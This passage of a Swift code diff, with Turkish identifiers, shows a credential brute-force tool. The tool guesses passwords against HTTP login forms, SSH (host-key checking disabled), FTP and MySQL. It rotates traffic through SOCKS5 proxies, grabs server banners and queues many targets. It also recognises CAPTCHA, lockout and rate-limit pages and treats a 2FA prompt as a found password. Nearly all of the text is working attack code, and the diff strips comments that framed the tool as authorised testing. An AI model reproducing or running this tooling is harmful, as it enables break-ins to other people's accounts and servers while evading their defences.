+        let govde = parcalar.joined(separator: "&")
+
+        var req = URLRequest(url: url)
+        req.httpMethod = "POST"; req.timeoutInterval = 6
+        req.setValue("application/x-www-form-urlencoded", forHTTPHeaderField: "Content-Type")
+        req.httpBody = govde.data(using: .utf8)
+
+        do {
+            let (veri, yanit) = try await oturum.data(for: req)
+            guard let http = yanit as? HTTPURLResponse else { return (.hata, "Yanıt okunamadı") }
+            let metin = String(data: veri, encoding: .utf8) ?? ""
+            var basliklar: [String: String] = [:]
+            for (k, v) in http.allHeaderFields {
+                if let ks = k as? String, let vs = v as? String { basliklar[ks] = vs }
+            }
+            let r = self.formYanitiniAnalizEt(govde: metin, durum: http.statusCode,
+                                              basliklar: basliklar, ayarlar: ayarlar, baseline: baseline)
+            return (r.0, r.1)
+        } catch {
+            return (.hata, "Bağlantı: \(error.localizedDescription)")
+        }
+    }
+
+    func formYanitiniAnalizEt(
+        govde: String, durum: Int, basliklar: [String: String],
+        ayarlar: BruteFormAyarlar, baseline: FormBaseline?
+    ) -> (BruteSonucTuru, String) {
+        let alt = govde.lowercased()
+        let baseAlt = baseline?.govde.lowercased() ?? ""
+
+        // Baseline kontrolü: ifade GET login sayfasında da varsa → güvenilmez.
+        let basariEtkin = !ayarlar.basariIfadesi.isEmpty && !baseAlt.contains(ayarlar.basariIfadesi.lowercased())
+        let hataEtkin = !ayarlar.hataIfadesi.isEmpty && !baseAlt.contains(ayarlar.hataIfadesi.lowercased())
+
+        if !ayarlar.captchaIfadesi.isEmpty, alt.contains(ayarlar.captchaIfadesi.lowercased()) {
+            return (.hata, "CAPTCHA — sonuç belirlenemez")
+        }
+        let captcha = ["recaptcha", "hcaptcha", "cf-turnstile", "g-recaptcha",
+                       "verify you are human", "verify you are not a robot",
+                       "insan olduğunuzu doğrulayın", "robot olmadığınızı doğrulayın"]
+        for g in captcha where alt.contains(g) {
+            return (.hata, "CAPTCHA (\(g)) — sonuç belirlenemez")
+        }
+
+        if !ayarlar.kilitIfadesi.isEmpty, alt.contains(ayarlar.kilitIfadesi.lowercased()) {
+            return (.hata, "Kilit sinyali — sonuç belirlenemez")
+        }
+        let kilit = ["account locked", "hesap kilitli", "too many attempts",
+                     "çok fazla deneme", "temporarily blocked", "geçici olarak engellendi"]
+        for g in kilit where alt.contains(g) {
+            return (.hata, "Kilit (\(g))")
+        }
+
+        if !ayarlar.ikiFaktorIfadesi.isEmpty, alt.contains(ayarlar.ikiFaktorIfadesi.lowercased()) {
+            return (.basarili, "2FA ekranı — kimlik kabul")
+        }
+        let iki = ["verification code", "doğrulama kodu", "authenticator app", "two-factor", "2fa code"]
+        for g in iki where alt.contains(g) {
+            return (.basarili, "2FA ekranı (\(g)) — kimlik kabul")
+        }
+
+        if !ayarlar.yogunlukIfadesi.isEmpty, alt.contains(ayarlar.yogunlukIfadesi.lowercased()) {
+            return (.hata, "Rate limit")
+        }
+        let yg = ["rate limit", "too many requests", "slow down", "çok fazla istek"]
+        for g in yg where alt.contains(g) {
+            return (.hata, "Rate limit (\(g))")
+        }
+
+        if basariEtkin, alt.contains(ayarlar.basariIfadesi.lowercased()) {
+            return (.basarili, "Başarı ifadesi bulundu")
+        }
+        if hataEtkin, alt.contains(ayarlar.hataIfadesi.lowercased()) {
+            return (.hatali, "Hata ifadesi bulundu")
+        }
+
+        if (300..<400).contains(durum), ayarlar.yonlendirmeBasarili {
+            return (.basarili, "HTTP \(durum) yönlendirme — başarı sayıldı")
+        }
+        if !ayarlar.basariCereziAdi.isEmpty {
+            for (k, v) in basliklar where k.lowercased() == "set-cookie" && v.contains(ayarlar.basariCereziAdi) {
+                return (.basarili, "Başarı çerezi (\(ayarlar.basariCereziAdi))")
+            }
+        }
+
+        switch durum {
+        case 200..<300:
+            if let b = baseline, b.uzunluk > 0 {
+                let oran = abs(govde.utf8.count - b.uzunluk) / max(b.uzunluk, 1)
+                if oran > 0.5 {
+                    return (.hata, "HTTP \(durum) — baseline'dan %\(Int(oran*100)) farklı (belirsiz)")
+                }
+            }
+            return (.hatali, "HTTP \(durum) — kesin başarı sinyali yok")
+        case 401, 403: return (.hatali, "HTTP \(durum) — red")
+        default: return (.hata, "HTTP \(durum) — beklenmeyen")
+        }
+    }
+}
+
+actor BruteSSHKutusu {
+    private var client: SSHClient?
+    private(set) var zamanAsimiOldu = false
+    func ayarla(_ c: SSHClient) async {
+        client = c
+        if zamanAsimiOldu { try? await c.close() }
+    }
+    func zamanAsimiIsaretle() async {
+        zamanAsimiOldu = true
+        if let c = client { try? await c.close() }
+    }
+}
+
+extension BruteMotor {
+    func sshDene(hedefIP: String, port: Int, kullanici: String, sifre: String, zamanAsimiSn: Double) async -> (BruteSonucTuru, String) {
+        let kutu = BruteSSHKutusu()
+        return await withTaskGroup(of: (BruteSonucTuru, String).self) { g in
+            g.addTask {
+                do {
+                    let c = try await SSHClient.connect(
+                        host: hedefIP, port: port,
+                        authenticationMethod: .passwordBased(username: kullanici, password: sifre),
+                        hostKeyValidator: .acceptAnything(), reconnect: .never)
+                    await kutu.ayarla(c)
+                    if await kutu.zamanAsimiOldu {
+                        return (.zamanAsimi, "Zaman aşımı sonrası — sayılmadı")
+                    }
+                    try? await c.close()
+                    return (.basarili, "SSH girişi başarılı")
+                } catch { return self.sshHatasiniSinifla(error) }
+            }
+            g.addTask {
+                try? await Task.sleep(nanoseconds: UInt64(zamanAsimiSn * 1_000_000_000))
+                await kutu.zamanAsimiIsaretle()
+                return (.zamanAsimi, "Zaman aşımı (\(Int(zamanAsimiSn))sn)")
+            }
+            var s: (BruteSonucTuru, String) = (.hata, "iptal")
+            for await r in g { s = r; g.cancelAll(); break }
+            return s
+        }
+    }
+    private func sshHatasiniSinifla(_ error: Error) -> (BruteSonucTuru, String) {
+        let m = "\(error)".lowercased()
+        let engel = ["too many", "max auth", "administratively prohibited", "try again", "rate limit", "service not available"]
+        if engel.contains(where: { m.contains($0) }) {
+            return (.hata, "Sunucu engelliyor: \(error)")
+        }
+        let yanlis = ["authentication failed", "all configured authentication methods failed", "permission denied"]
+        if yanlis.contains(where: { m.contains($0) }) {
+            return (.hatali, "Yanlış kullanıcı/şifre (ham: \(error))")
+        }
+        return (.hata, hataMesaji(error))
     }
 }
 
 final class BruteSoket {
     private let baglanti: NWConnection
+    private var arabellek = Data()
     private init(_ c: NWConnection) { baglanti = c }
 
     static func ac(hedefIP: String, port: Int, proxy: String?, zamanAsimiSn: Double = 6) async throws -> BruteSoket {
-        if let proxy = proxy, let (pIP, pPort) = ayristir(proxy) {
+        if let proxy = proxy {
+            guard let (pIP, pPort) = ayristir(proxy) else { throw BruteSoketHata.gecersizProxy }
             let c = try await tcpBaglan(ip: pIP, port: pPort, zamanAsimiSn: zamanAsimiSn)
-            try await socks5BaglantiKur(c, hedefIP: hedefIP, hedefPort: port)
-            return BruteSoket(c)
-        } else {
-            let c = try await tcpBaglan(ip: hedefIP, port: port, zamanAsimiSn: zamanAsimiSn)
+            try await socks5Kur(c, hedefIP: hedefIP, hedefPort: port)
             return BruteSoket(c)
         }
+        let c = try await tcpBaglan(ip: hedefIP, port: port, zamanAsimiSn: zamanAsimiSn)
+        return BruteSoket(c)
     }
-
     private static func ayristir(_ s: String) -> (String, Int)? {
         let p = s.split(separator: ":")
-        guard p.count == 2, let port = Int(p[1]) else { return nil }
+        guard p.count == 2, let port = Int(p[1]), port > 0, port <= 65535 else { return nil }
         return (String(p[0]), port)
     }
-
     private static func ipv4Bayt(_ s: String) -> [UInt8]? {
-        let parcalar = s.split(separator: ".")
-        guard parcalar.count == 4 else { return nil }
-        var sonuc: [UInt8] = []
-        for p in parcalar {
-            guard let deger = UInt8(p) else { return nil }
-            sonuc.append(deger)
-        }
-        return sonuc
+        let p = s.split(separator: "."); guard p.count == 4 else { return nil }
+        var o: [UInt8] = []
+        for x in p { guard let v = UInt8(x) else { return nil }; o.append(v) }
+        return o
     }
-
     private static func tcpBaglan(ip: String, port: Int, zamanAsimiSn: Double) async throws -> NWConnection {
         guard port > 0, port <= 65535, let nwPort = NWEndpoint.Port(rawValue: UInt16(port)) else {
             throw BruteSoketHata.baglanamadi
         }
-        return try await withCheckedThrowingContinuation { (cont: CheckedContinuation<NWConnection, Error>) in
-            let kilit = NSLock()
-            var devam = false
-            let c = NWConnection(host: NWEndpoint.Host(ip), port: nwPort, using: .tcp)
-            func tekSeferBitir(_ islem: () -> Void) {
-                kilit.lock()
-                let zatenBitti = devam
-                if !zatenBitti { devam = true }
-                kilit.unlock()
-                if !zatenBitti { islem() }
-            }
-            c.stateUpdateHandler = { durum in
-                switch durum {
-                case .ready: tekSeferBitir { cont.resume(returning: c) }
-                case .failed(let e): tekSeferBitir { cont.resume(throwing: e) }
-                case .cancelled: tekSeferBitir { cont.resume(throwing: BruteSoketHata.baglanamadi) }
-                default: break
+        let c = NWConnection(host: NWEndpoint.Host(ip), port: nwPort, using: .tcp)
+        return try await withTaskCancellationHandler {
+            try await withCheckedThrowingContinuation { (cont: CheckedContinuation<NWConnection, Error>) in
+                let k = NSLock(); var bitti = false
+                func bitir(_ islem: () -> Void) {
+                    k.lock(); let z = bitti; if !z { bitti = true }; k.unlock()
+                    if !z { islem() }
+                }
+                c.stateUpdateHandler = { d in
+                    switch d {
+                    case .ready: bitir { cont.resume(returning: c) }
+                    case .failed(let e): bitir { cont.resume(throwing: e) }
+                    case .cancelled: bitir { cont.resume(throwing: BruteSoketHata.baglanamadi) }
+                    default: break
+                    }
+                }
+                c.start(queue: .global())
+                DispatchQueue.global().asyncAfter(deadline: .now() + zamanAsimiSn) {
+                    bitir { c.cancel(); cont.resume(throwing: BruteSoketHata.tcpZamanAsimi) }
                 }
             }
-            c.start(queue: .global())
-            DispatchQueue.global().asyncAfter(deadline: .now() + zamanAsimiSn) {
-                tekSeferBitir { c.cancel(); cont.resume(throwing: BruteSoketHata.tcpZamanAsimi) }
-            }
-        }
+        } onCancel: { c.cancel() }
     }
-
-    private static func socks5BaglantiKur(_ c: NWConnection, hedefIP: String, hedefPort: Int) async throws {
+    private static func socks5Kur(_ c: NWConnection, hedefIP: String, hedefPort: Int) async throws {
         try await yazStatik(c, Data([0x05, 0x01, 0x00]))
-        let secim = try await okuTamSayida(c, 2)
-        guard secim.count == 2, secim[0] == 0x05, secim[1] == 0x00 else { throw BruteSoketHata.proxyReddetti }
-
-        var istek = Data([0x05, 0x01, 0x00])
-        if let ipv4 = ipv4Bayt(hedefIP) {
-            istek.append(0x01)
-            istek.append(contentsOf: ipv4)
+        let s = try await okuTamStatik(c, 2)
+        guard s.count == 2, s[0] == 0x05, s[1] == 0x00 else { throw BruteSoketHata.proxyReddetti }
+        var i = Data([0x05, 0x01, 0x00])
+        if let v4 = ipv4Bayt(hedefIP) {
+            i.append(0x01); i.append(contentsOf: v4)
         } else {
-            istek.append(0x03)
-            let adresVerisi = Array(hedefIP.utf8)
-            istek.append(UInt8(adresVerisi.count))
-            istek.append(contentsOf: adresVerisi)
+            i.append(0x03)
+            let a = Array(hedefIP.utf8); i.append(UInt8(a.count)); i.append(contentsOf: a)
         }
-        istek.append(UInt8((hedefPort >> 8) & 0xFF))
-        istek.append(UInt8(hedefPort & 0xFF))
-        try await yazStatik(c, istek)
-
-        let yanit = try await okuTamSayida(c, 4)
-        guard yanit.count == 4, yanit[1] == 0x00 else { throw BruteSoketHata.proxyReddetti }
-        switch yanit[3] {
-        case 0x01: _ = try await okuTamSayida(c, 4 + 2)
+        i.append(UInt8((hedefPort >> 8) & 0xFF))
+        i.append(UInt8(hedefPort & 0xFF))
+        try await yazStatik(c, i)
+        let y = try await okuTamStatik(c, 4)
+        guard y.count == 4, y[1] == 0x00 else { throw BruteSoketHata.proxyReddetti }
+        switch y[3] {
+        case 0x01: _ = try await okuTamStatik(c, 6)
         case 0x03:
-            let uzunluk = try await okuTamSayida(c, 1)
-            _ = try await okuTamSayida(c, Int(uzunluk[0]) + 2)
-        case 0x04: _ = try await okuTamSayida(c, 16 + 2)
+            let u = try await okuTamStatik(c, 1)
+            _ = try await okuTamStatik(c, Int(u[0]) + 2)
+        case 0x04: _ = try await okuTamStatik(c, 18)
         default: break
         }
     }
-
-    private static func yazStatik(_ c: NWConnection, _ veri: Data) async throws {
-        try await withCheckedThrowingContinuation { (cont: CheckedContinuation<Void, Error>) in
-            c.send(content: veri, completion: .contentProcessed { hata in
-                if let hata = hata { cont.resume(throwing: hata) } else { cont.resume() }
-            })
-        }
-    }
-
-    private static func okuTamSayida(_ c: NWConnection, _ adet: Int) async throws -> Data {
-        try await withCheckedThrowingContinuation { (cont: CheckedContinuation<Data, Error>) in
-            c.receive(minimumIncompleteLength: adet, maximumLength: adet) { veri, _, _, hata in
-                if let hata = hata { cont.resume(throwing: hata); return }
-                guard let veri = veri, veri.count == adet else { cont.resume(throwing: BruteSoketHata.bosYanit); return }
-                cont.resume(returning: veri)
+    private static func yazStatik(_ c: NWConnection, _ v: Data) async throws {
+        try await withTaskCancellationHandler {
+            try await withCheckedThrowingContinuation { (cont: CheckedContinuation<Void, Error>) in
+                c.send(content: v, completion: .contentProcessed { hata in
+                    if let hata = hata { cont.resume(throwing: hata) } else { cont.resume() }
+                })
             }
-        }
+        } onCancel: { c.cancel() }
     }
-
-    private static func okuParca(_ c: NWConnection) async throws -> Data {
-        try await withCheckedThrowingContinuation { (cont: CheckedContinuation<Data, Error>) in
-            c.receive(minimumIncompleteLength: 1, maximumLength: 4096) { veri, _, _, hata in
-                if let hata = hata { cont.resume(throwing: hata); return }
-                guard let veri = veri, !veri.isEmpty else { cont.resume(throwing: BruteSoketHata.bosYanit); return }
-                cont.resume(returning: veri)
+    private static func okuParcaStatik(_ c: NWConnection) async throws -> Data {
+        try await withTaskCancellationHandler {
+            try await withCheckedThrowingContinuation { (cont: CheckedContinuation<Data, Error>) in
+                c.receive(minimumIncompleteLength: 1, maximumLength: 16384) { v, _, _, hata in
+                    if let hata = hata { cont.resume(throwing: hata); return }
+                    guard let v = v, !v.isEmpty else { cont.resume(throwing: BruteSoketHata.bosYanit); return }
+                    cont.resume(returning: v)
+                }
             }
-        }
+        } onCancel: { c.cancel() }
     }
-
+    private static func okuTamStatik(_ c: NWConnection, _ n: Int) async throws -> Data {
+        var b = Data()
+        while b.count < n { b.append(try await okuParcaStatik(c)) }
+        return b
+    }
+    private func okuTam(_ n: Int) async throws -> Data {
+        while arabellek.count < n { arabellek.append(try await BruteSoket.okuParcaStatik(baglanti)) }
+        let out = Data(arabellek.prefix(n))
+        arabellek = Data(arabellek.dropFirst(n))
+        return out
+    }
     func yaz(_ s: String) async throws {
         try await BruteSoket.yazStatik(baglanti, (s + "\r\n").data(using: .utf8)!)
     }
-
     func yanitOku() async throws -> String {
-        var arabellek = Data()
-        let maksBoyut = 64 * 1024
+        let maks = 64 * 1024
         while true {
-            arabellek.append(try await BruteSoket.okuParca(baglanti))
-            if arabellek.count > maksBoyut { throw BruteSoketHata.cokBuyukYanit }
-            guard let metin = String(data: arabellek, encoding: .utf8) else { continue }
-            let satirlar = metin.components(separatedBy: "\r\n").filter { !$0.isEmpty }
-            if let son = satirlar.last, son.count >= 4 {
-                let kod = son.prefix(3)
-                let ayiraç = son[son.index(son.startIndex, offsetBy: 3)]
-                if ayiraç == " " && kod.allSatisfy({ $0.isNumber }) {
-                    return son
+            if let m = String(data: arabellek, encoding: .utf8) {
+                let p = m.components(separatedBy: "\r\n")
+                if p.count >= 2 {
+                    let tam = p.dropLast()
+                    for (idx, satir) in tam.enumerated() {
+                        if satir.count >= 4,
+                           satir.prefix(3).allSatisfy({ $0.isNumber }),
+                           satir[satir.index(satir.startIndex, offsetBy: 3)] == " " {
+                            let sonuc = tam.prefix(idx + 1).joined(separator: "\r\n")
+                            let tuk = (sonuc + "\r\n").utf8.count
+                            arabellek = Data(arabellek.dropFirst(min(tuk, arabellek.count)))
+                            return sonuc
+                        }
+                    }
                 }
             }
+            if arabellek.count > maks { throw BruteSoketHata.cokBuyukYanit }
+            arabellek.append(try await BruteSoket.okuParcaStatik(baglanti))
         }
     }
-
-    // YENİ: FTP'nin çok satırlı yanıt koduna bakmadan, bağlantı açılır
-    // açılmaz gelen İLK satırı okur. SSH banner'ı ("SSH-2.0-...") bu
-    // formatta olmadığından yanitOku() SSH için kullanılamaz, sonsuz
-    // beklemeye girerdi.
     func ilkSatiriOku() async throws -> String {
-        var arabellek = Data()
-        let maksBoyut = 4096
+        let maks = 4096
         while true {
-            arabellek.append(try await BruteSoket.okuParca(baglanti))
-            if arabellek.count > maksBoyut { throw BruteSoketHata.cokBuyukYanit }
-            guard let metin = String(data: arabellek, encoding: .utf8) else { continue }
-            if let aralık = metin.range(of: "\n") {
-                return String(metin[..<aralık.lowerBound]).trimmingCharacters(in: .whitespacesAndNewlines)
+            if let m = String(data: arabellek, encoding: .utf8), let ar = m.range(of: "\n") {
+                let s = String(m[..<ar.lowerBound]).trimmingCharacters(in: .whitespacesAndNewlines)
+                let tuk = m.distance(from: m.startIndex, to: ar.upperBound)
+                arabellek = Data(arabellek.dropFirst(min(tuk, arabellek.count)))
+                return s
             }
+            if arabellek.count > maks { throw BruteSoketHata.cokBuyukYanit }
+            arabellek.append(try await BruteSoket.okuParcaStatik(baglanti))
         }
     }
-
+    func mysqlYazPaket(_ payload: Data, seq: UInt8) async throws {
+        var pkt = Data()
+        let len = payload.count
+        pkt.append(UInt8(len & 0xFF))
+        pkt.append(UInt8((len >> 8) & 0xFF))
+        pkt.append(UInt8((len >> 16) & 0xFF))
+        pkt.append(seq); pkt.append(payload)
+        try await BruteSoket.yazStatik(baglanti, pkt)
+    }
+    func mysqlOkuPaket() async throws -> Data {
+        let h = try await okuTam(4)
+        let len = Int(h[0]) | (Int(h[1]) << 8) | (Int(h[2]) << 16)
+        if len > 16 * 1024 * 1024 { throw BruteSoketHata.cokBuyukYanit }
+        if len == 0 { return Data() }
+        return try await okuTam(len)
+    }
     func cancel() { baglanti.cancel() }
 }
 
-// YENİ: Taramadan ÖNCE, hiç giriş denemeden sunucunun kendi gönderdiği
-// banner'ı (SSH sürümü, FTP karşılama mesajı, HTTP Server başlığı) okur.
-// Tamamen pasif ve zararsızdır — nc/telnet ile de aynı bilgi görülebilir.
-// Hangi yazılım/sürümün çalıştığını bilmek, raporlamada ve hangi bilinen
-// zafiyetlerin aranacağına karar vermede işe yarar.
 struct BruteBanner: Identifiable {
     let id = UUID()
     let hedef: String
@@ -1040,134 +1229,103 @@ struct BruteBanner: Identifiable {
 enum BruteBannerAlici {
     static func al(hedefIP: String, port: Int, protokol: BruteProtokol, zamanAsimiSn: Double = 5) async -> BruteBanner? {
         switch protokol {
-        case .ssh, .ftp:
-            return await soketBannerAl(hedefIP: hedefIP, port: port, protokol: protokol, zamanAsimiSn: zamanAsimiSn)
-        case .httpBasic, .httpForm:
-            return await httpBannerAl(hedefIP: hedefIP, port: port, protokol: protokol, zamanAsimiSn: zamanAsimiSn)
+        case .ssh, .ftp: return await soketBannerAl(hedefIP: hedefIP, port: port, protokol: protokol, zamanAsimiSn: zamanAsimiSn)
+        case .mysql: return await mysqlBannerAl(hedefIP: hedefIP, port: port, protokol: protokol, zamanAsimiSn: zamanAsimiSn)
+        case .httpBasic, .httpForm: return await httpBannerAl(hedefIP: hedefIP, port: port, protokol: protokol, zamanAsimiSn: zamanAsimiSn)
         }
     }
-
     private static func soketBannerAl(hedefIP: String, port: Int, protokol: BruteProtokol, zamanAsimiSn: Double) async -> BruteBanner? {
         await BruteZamanAsimi.calistir(zamanAsimiSn, varsayilan: nil) {
             do {
-                let baglanti = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: nil, zamanAsimiSn: zamanAsimiSn)
-                defer { baglanti.cancel() }
-                let satir = try await baglanti.ilkSatiriOku()
-                return BruteBanner(hedef: hedefIP, port: port, protokol: protokol, banner: satir, alinanZaman: Date())
-            } catch {
-                return nil
-            }
+                let b = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: nil, zamanAsimiSn: zamanAsimiSn)
+                defer { b.cancel() }
+                let s = try await b.ilkSatiriOku()
+                return BruteBanner(hedef: hedefIP, port: port, protokol: protokol, banner: s, alinanZaman: Date())
+            } catch { return nil }
         }
     }
-
-    private static func httpBannerAl(hedefIP: String, port: Int, protokol: BruteProtokol, zamanAsimiSn: Double) async -> BruteBanner? {
-        let semaIceriyorMu = hedefIP.lowercased().hasPrefix("http://") || hedefIP.lowercased().hasPrefix("https://")
-        let temelAdres = semaIceriyorMu ? hedefIP : "http://\(hedefIP):\(port)"
-        guard let url = URL(string: temelAdres) else { return nil }
-        var istek = URLRequest(url: url)
-        istek.httpMethod = "HEAD"
-        istek.timeoutInterval = zamanAsimiSn
-        do {
-            let (_, yanit) = try await URLSession.shared.data(for: istek)
-            guard let http = yanit as? HTTPURLResponse else { return nil }
-            let sunucu = http.value(forHTTPHeaderField: "Server") ?? "Bilinmiyor"
-            return BruteBanner(hedef: hedefIP, port: port, protokol: protokol, banner: "HTTP \(http.statusCode) — Server: \(sunucu)", alinanZaman: Date())
-        } catch {
-            return nil
+    private static func mysqlBannerAl(hedefIP: String, port: Int, protokol: BruteProtokol, zamanAsimiSn: Double) async -> BruteBanner? {
+        await BruteZamanAsimi.calistir(zamanAsimiSn, varsayilan: nil) {
+            do {
+                let b = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: nil, zamanAsimiSn: zamanAsimiSn)
+                defer { b.cancel() }
+                let h = try await b.mysqlOkuPaket()
+                guard h.count >= 4, h[0] == 10 else { return nil }
+                var j = 1
+                while j < h.count && h[j] != 0 { j += 1 }
+                let surum = String(data: h[1..<j], encoding: .utf8) ?? ""
+                return BruteBanner(hedef: hedefIP, port: port, protokol: protokol, banner: "MySQL \(surum)", alinanZaman: Date())
+            } catch { return nil }
         }
+    }
+    private static func httpBannerAl(hedefIP: String, port: Int, protokol: BruteProtokol, zamanAsimiSn: Double) async -> BruteBanner? {
+        let sema = hedefIP.lowercased().hasPrefix("http://") || hedefIP.lowercased().hasPrefix("https://")
+            ? hedefIP : "http://\(hedefIP):\(port)"
+        guard let url = URL(string: sema) else { return nil }
+        var r = URLRequest(url: url); r.httpMethod = "HEAD"; r.timeoutInterval = zamanAsimiSn
+        do {
+            let (_, y) = try await URLSession.shared.data(for: r)
+            guard let h = y as? HTTPURLResponse else { return nil }
+            let s = h.value(forHTTPHeaderField: "Server") ?? "Bilinmiyor"
+            return BruteBanner(hedef: hedefIP, port: port, protokol: protokol, banner: "HTTP \(h.statusCode) — Server: \(s)", alinanZaman: Date())
+        } catch { return nil }
     }
 }
 
-// YENİ: Birden fazla hedefi sırayla tarayan kuyruk yöneticisi. Aynı
-// BruteMotor'u tekrar tekrar kullanır, her hedef bitince özetini saklar.
 @MainActor
 final class BruteKuyrukYoneticisi: ObservableObject {
     @Published var siradakiHedefler: [String] = []
     @Published var tamamlananlar: [BruteHedefSonucu] = []
     @Published var suankiHedef: String? = nil
     @Published var kuyrukCalisiyor = false
-
     private var durdurmaIstegi = false
+    private weak var motor: BruteMotor?
 
-    func durdur() {
-        durdurmaIstegi = true
-    }
+    func durdur() { durdurmaIstegi = true; motor?.durdur() }
 
     func calistir(
-        motor: BruteMotor,
-        hedefler: [String],
-        protokol: BruteProtokol,
-        port: Int,
-        kullanicilar: [String],
-        sifreler: [String],
-        proxyListesi: [String],
-        proxyKullan: Bool,
-        hiz: Int,
-        ilkBasarilidaDur: Bool,
-        akilliSiralama: Bool = false,
-        akilliMutasyon: Bool = false
+        motor: BruteMotor, hedefler: [String], protokol: BruteProtokol, port: Int,
+        kullanicilar: [String], sifreler: [String],
+        proxyListesi: [String], proxyKullan: Bool, hiz: Int,
+        ilkBasarilidaDur: Bool, akilliSiralama: Bool = false, akilliMutasyon: Bool = false
     ) async {
         guard !kuyrukCalisiyor else { return }
-        kuyrukCalisiyor = true
-        durdurmaIstegi = false
-        siradakiHedefler = sirasizTekillestir(hedefler)
-        tamamlananlar = []
-
+        self.motor = motor
+        kuyrukCalisiyor = true; durdurmaIstegi = false
+        siradakiHedefler = tekille(hedefler); tamamlananlar = []
         for hedef in siradakiHedefler {
             if durdurmaIstegi { break }
             suankiHedef = hedef
-
             await motor.baslat(
                 protokol: protokol, hedefIP: hedef, port: port,
                 kullanicilar: kullanicilar, sifreler: sifreler,
                 proxyListesi: proxyListesi, proxyKullan: proxyKullan,
                 hiz: hiz, ilkBasarilidaDur: ilkBasarilidaDur,
-                akilliSiralama: akilliSiralama, akilliMutasyon: akilliMutasyon
-            )
-
-            let sonuc = BruteHedefSonucu(
-                hedef: hedef,
-                bulunanlar: motor.bulunanlar,
-                denenen: motor.denenen,
-                toplam: motor.toplam,
-                durum: motor.durum
-            )
-            tamamlananlar.append(sonuc)
-
+                akilliSiralama: akilliSiralama, akilliMutasyon: akilliMutasyon)
+            tamamlananlar.append(BruteHedefSonucu(
+                hedef: hedef, bulunanlar: motor.bulunanlar,
+                denenen: motor.denenen, toplam: motor.toplam, durum: motor.durum))
             BruteGecmis.kaydet(BruteGecmisKaydi(
                 hedef: hedef, protokolHam: protokol.rawValue, tarih: Stamp.now(),
-                bulunanlar: motor.bulunanlar, denenen: motor.denenen, toplam: motor.toplam
-            ))
+                bulunanlar: motor.bulunanlar, denenen: motor.denenen, toplam: motor.toplam))
         }
-
         siradakiHedefler = siradakiHedefler.filter { h in !tamamlananlar.contains { $0.hedef == h } }
-        suankiHedef = nil
-        kuyrukCalisiyor = false
+        suankiHedef = nil; kuyrukCalisiyor = false
     }
-
-    private func sirasizTekillestir(_ liste: [String]) -> [String] {
-        var gorulen = Set<String>()
-        var sonuc: [String] = []
-        for e in liste where !gorulen.contains(e) {
-            gorulen.insert(e)
-            sonuc.append(e)
-        }
-        return sonuc
+    private func tekille(_ l: [String]) -> [String] {
+        var g = Set<String>(); var s: [String] = []
+        for e in l where !g.contains(e) { g.insert(e); s.append(e) }
+        return s
     }
-
     func ozetMetni() -> String {
-        var satirlar = ["# Çoklu Hedef Tarama Özeti", "# Oluşturulma: \(Stamp.now())", ""]
-        for sonuc in tamamlananlar {
-            satirlar.append("## \(sonuc.hedef)")
-            satirlar.append("Durum: \(sonuc.durum)")
-            if sonuc.bulunanlar.isEmpty {
-                satirlar.append("Bulunan: yok")
-            } else {
-                satirlar.append("Bulunan: " + sonuc.bulunanlar.joined(separator: ", "))
-            }
-            satirlar.append("")
+        var s = ["# Çoklu Hedef Özeti", "# \(Stamp.now())", ""]
+        for x in tamamlananlar {
+            s.append("## \(x.hedef)")
+            s.append("Durum: \(x.durum)")
+            s.append("Bulunan: " + (x.bulunanlar.isEmpty ? "yok" : x.bulunanlar.joined(separator: ", ")))
+            s.append("")
         }
-        return satirlar.joined(separator: "\n")
+        return s.joined(separator: "\n")
     }
 }
 
@@ -1180,17 +1338,6 @@ struct BruteHedefSonucu: Identifiable {
     let durum: String
 }
 
-// MARK: ════════════════════════════════════════════════════════════════
-// MARK: - GÜVENLİK SERTLEŞTİRMESİ: Denetim Günlüğü (Audit Log)
-// MARK: ════════════════════════════════════════════════════════════════
-//
-// BruteGecmis sadece son 30 kaydı (bulunanlar dahil) tutar ve kullanım
-// amacı "sonuçları hatırlamak"tır. Bu günlük farklı bir amaca hizmet
-// eder: HANGİ hedefin NE ZAMAN tarandığını — şifre/kullanıcı adı
-// İÇERMEDEN — çok daha uzun süre (200 kayıt) saklar. Böylece ileride
-// "bu hedefi ne zaman, yetkili olarak test ettim" diye geriye dönük
-// gösterebileceğin bir kayıt oluşur. Hassas veri içermediği için düz
-// metin saklanması güvenlik açısından sorun değildir.
 struct BruteDenetimKaydi: Codable, Identifiable {
     var id = UUID()
     let hedef: String
@@ -1202,60 +1349,38 @@ struct BruteDenetimKaydi: Codable, Identifiable {
 
 enum BruteDenetimGunlugu {
     private static let anahtar = "brute.denetimGunlugu"
-    private static let maksKayit = 200
-
+    private static let maks = 200
     @discardableResult
     static func baslangicKaydet(hedef: String, protokol: BruteProtokol) -> UUID {
-        let kayit = BruteDenetimKaydi(
-            hedef: hedef,
-            protokolHam: protokol.rawValue,
-            baslangicZamani: Stamp.now(),
-            bitisZamani: nil,
-            sonuc: "Devam ediyor"
-        )
-        var liste = hepsi()
-        liste.insert(kayit, at: 0)
-        if liste.count > maksKayit { liste = Array(liste.prefix(maksKayit)) }
-        kaydetListe(liste)
-        return kayit.id
+        let k = BruteDenetimKaydi(hedef: hedef, protokolHam: protokol.rawValue,
+            baslangicZamani: Stamp.now(), bitisZamani: nil, sonuc: "Devam ediyor")
+        var l = hepsi(); l.insert(k, at: 0)
+        if l.count > maks { l = Array(l.prefix(maks)) }
+        kaydetListe(l); return k.id
     }
-
     static func bitisKaydet(id: UUID, sonuc: String) {
-        var liste = hepsi()
-        guard let indeks = liste.firstIndex(where: { $0.id == id }) else { return }
-        liste[indeks].bitisZamani = Stamp.now()
-        liste[indeks].sonuc = sonuc
-        kaydetListe(liste)
+        var l = hepsi()
+        guard let i = l.firstIndex(where: { $0.id == id }) else { return }
+        l[i].bitisZamani = Stamp.now(); l[i].sonuc = sonuc
+        kaydetListe(l)
     }
-
     static func hepsi() -> [BruteDenetimKaydi] {
-        guard let veri = UserDefaults.standard.data(forKey: anahtar),
-              let liste = try? JSONDecoder().decode([BruteDenetimKaydi].self, from: veri) else { return [] }
-        return liste
+        guard let v = UserDefaults.standard.data(forKey: anahtar),
+              let l = try? JSONDecoder().decode([BruteDenetimKaydi].self, from: v) else { return [] }
+        return l
     }
-
-    private static func kaydetListe(_ liste: [BruteDenetimKaydi]) {
-        guard let veri = try? JSONEncoder().encode(liste) else { return }
-        UserDefaults.standard.set(veri, forKey: anahtar)
+    private static func kaydetListe(_ l: [BruteDenetimKaydi]) {
